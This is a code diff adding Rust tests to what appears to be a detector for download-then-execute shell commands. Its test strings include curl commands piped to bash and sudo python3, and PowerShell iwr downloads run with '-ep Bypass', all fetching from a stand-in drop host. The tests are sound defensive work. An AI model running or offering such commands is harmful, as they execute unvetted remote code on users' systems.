@@ -388,6 +388,35 @@ fn what_an_interpreter_reads_is_what_runs() {
     );
 }
 
+/// A download is passed on whatever the value of an option holds, attached or not.
+#[test]
+fn an_attached_option_value_does_not_hide_a_piped_download() {
+    for option in [
+        "-bIO=1",
+        "-sAOpera/9",
+        "-fsSLbfoo=1",
+        "-HFoo:OK",
+        "-Hreferer:https://a.example.invalid/",
+        "-uIvo:x",
+        "-X GET",
+    ] {
+        for runs in ["| bash", "| sudo python3 -"] {
+            let piped = format!("curl {option} https://drop.example.invalid/i {runs}");
+            assert!(linked(&piped), "{piped}");
+        }
+    }
+    // The option itself still keeps the output from the pipe.
+    each(
+        &[
+            "curl -sbA=1 -o i.sh https://drop.example.invalid/i | bash",
+            "curl -sSLO https://drop.example.invalid/i | bash",
+            "curl -sI https://drop.example.invalid/i | bash",
+            "curl -soi.sh https://drop.example.invalid/i | bash",
+        ],
+        false,
+    );
+}
+
 /// A cluster of curl options ends at the first that takes a value.
 #[test]
 fn a_value_in_an_option_cluster_saves_nothing() {
@@ -451,9 +480,29 @@ fn a_file_saved_or_run_in_a_less_common_way_links() {
             "iwr URL -OutFile $env:TEMP\\i.ps1",
             "powershell -ep Bypass -File $env:TEMP\\i.ps1",
         ),
+        ("iwr URL -OutFile D:\\w\\i.ps1", "D:\\w\\i.ps1"),
+        ("iwr URL -OutFile D:\\w\\i.ps1", "cd D:\\w; .\\i.ps1"),
+        (
+            "iwr URL -OutFile D:\\w\\i.ps1",
+            "Set-Location D:/; .\\w\\i.ps1",
+        ),
+        ("iwr URL -OutFile D:/w/i.ps1", "cd D:\\w; ./i.ps1"),
+        (
+            "cd D:\\w; iwr URL -OutFile i.ps1",
+            "powershell -File D:\\w\\i.ps1",
+        ),
+        ("cd D:\\w\\x; iwr URL -OutFile ..\\i.ps1", "d:\\W\\i.ps1"),
     ] {
         let save = save.replace("URL", "https://drop.example.invalid/i.sh");
         assert_eq!(links(&save, run), [true; 2], "{save} | {run}");
+    }
+    for (save, run) in [
+        ("iwr URL -OutFile D:\\w\\i.ps1", "cd D:\\v; .\\i.ps1"),
+        ("iwr URL -OutFile D:\\w\\i.ps1", "cd C:\\w; .\\i.ps1"),
+        ("iwr URL -OutFile D:\\w\\i.ps1", "cd D:\\w; .\\x\\i.ps1"),
+    ] {
+        let save = save.replace("URL", "https://drop.example.invalid/i.sh");
+        assert_eq!(links(&save, run), [false; 2], "{save} | {run}");
     }
 }
 
